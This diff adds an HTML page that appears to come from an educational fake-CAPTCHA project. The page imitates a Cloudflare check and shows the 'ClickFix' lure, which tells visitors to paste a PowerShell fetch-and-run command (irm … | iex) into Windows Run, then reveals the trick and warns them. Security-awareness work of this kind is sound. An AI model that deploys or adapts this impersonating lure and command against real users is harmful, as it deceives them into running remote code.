@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<!--
+  dont-trust-this-captcha — educational fake-CAPTCHA demonstration.
+  The PowerShell payload served here is harmless; it prints a warning.
+  Deploying a modified copy of this page to deceive real users is FORBIDDEN
+  by the author's license and is a criminal act in most jurisdictions.
+  Source:  https://github.com/l5z12/dont-trust-this-captcha
+  License: AGPL-3.0-or-later
+-->
+<html lang="en-US" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta http-equiv="X-UA-Compatible" content="IE=Edge">
+<meta name="robots" content="noindex,nofollow">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Just a moment...</title>
+<link rel="icon" type="image/svg+xml" href="/favicon.svg">
+<link rel="stylesheet" href="/styles.css">
+<script src="https://challenges.cloudflare.com/turnstile/v0/api.js?onload=onTurnstileLoad" async defer></script>
+</head>
+<body>
+
+<div class="main-wrapper" role="main">
+  <div class="main-content">
+
+    <!-- Step 1: real Cloudflare interstitial -->
+    <section id="step1" class="stage">
+      <h1 class="hostname">example.com</h1>
+      <div id="step1-initial">
+        <h2 class="cf-h2 cf-h2-first">Performing security verification</h2>
+        <p class="cf-p">This website uses a security service to protect against malicious bots. This page is displayed while the website verifies you are not a bot.</p>
+        <div class="cf-challenge">
+          <div id="turnstile-loading" class="turnstile-loading hidden" aria-label="Loading">
+            <div class="lds-ring"><div></div><div></div><div></div><div></div></div>
+          </div>
+          <div id="turnstile-container"></div>
+        </div>
+      </div>
+      <div id="step1-verifying" class="hidden">
+        <h2 class="cf-h2 cf-h2-first waiting-h2">Verification successful. Waiting for <span class="verifying-host">example.com</span> to respond<span class="dots"></span></h2>
+      </div>
+    </section>
+
+    <!-- Step 2: fake "Additional verification" (ClickFix) -->
+    <section id="step2" class="stage hidden">
+      <div class="cf-badge" aria-hidden="true">
+        <picture>
+          <source media="(prefers-color-scheme: dark)" srcset="/cf-logo-dark.svg">
+          <img src="/cf-logo-light.svg" alt="Cloudflare" class="cf-badge-img">
+        </picture>
+      </div>
+      <h1 class="hostname">example.com</h1>
+      <h2 class="cf-h2 cf-h2-first">Additional Cloudflare verification required</h2>
+      <p class="cf-p">Your browser configuration requires a manual verification step. Complete the challenge below to continue.</p>
+      <ol class="fix-steps">
+        <li>Press <kbd>Win</kbd> + <kbd>R</kbd> to open the Run dialog.</li>
+        <li>Press <kbd>Ctrl</kbd> + <kbd>V</kbd> <span class="fix-muted">(command copied to clipboard)</span>.</li>
+        <li>Press <kbd>Enter</kbd>.</li>
+      </ol>
+      <div class="cmd" id="cmd">powershell -Command "irm https://.../verify/... | iex"</div>
+      <div class="copy-row">
+        <span id="copy-status"></span>
+        <button class="copy-btn" id="copy-btn" type="button">Copy</button>
+      </div>
+      <p class="cf-p waiting-p">Waiting for verification<span class="dots"></span></p>
+    </section>
+
+    <!-- Step 3: reveal -->
+    <section id="step3" class="stage hidden">
+      <div class="stop-emoji">&#128683;</div>
+      <h1 class="stop-title">STOP RIGHT THERE!</h1>
+      <p class="cf-p">You just ran an unknown PowerShell command from a website. Luckily this one was harmless — but <b>real attackers use this exact trick</b> to install malware. It's called <b>ClickFix</b>.</p>
+      <p class="cf-p"><a class="repo-link" href="https://github.com/l5z12/dont-trust-this-captcha" target="_blank" rel="noopener">github.com/l5z12/dont-trust-this-captcha</a></p>
+      <div class="rule-box">
+        <b>Rule.</b> Never paste a command into PowerShell, Windows Run, or a terminal unless you fully understand every part of it. No legitimate CAPTCHA will ever ask you to run a command on your computer.
+      </div>
+      <p class="cf-p victim-line">You are victim <b id="victim-num">#?</b> · <b id="count-reveal">?</b> people have been fooled by this demo.</p>
+    </section>
+
+  </div>
+</div>
+
+<div class="footer" role="contentinfo">
+  <div class="footer-inner">
+    <div class="footer-wrapper">
+      <div class="ray-id">Ray ID: <code id="ray"></code></div>
+      <div class="footer-link-wrapper">
+        <span class="footer-text">Performance and Security by <a href="https://www.cloudflare.com" target="_blank" rel="noopener">Cloudflare</a></span>
+        <span class="footer-divider"></span>
+        <a href="https://www.cloudflare.com/privacypolicy/" target="_blank" rel="noopener" class="footer-text">Privacy</a>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script src="/app.js" defer></script>
+</body>
+</html>
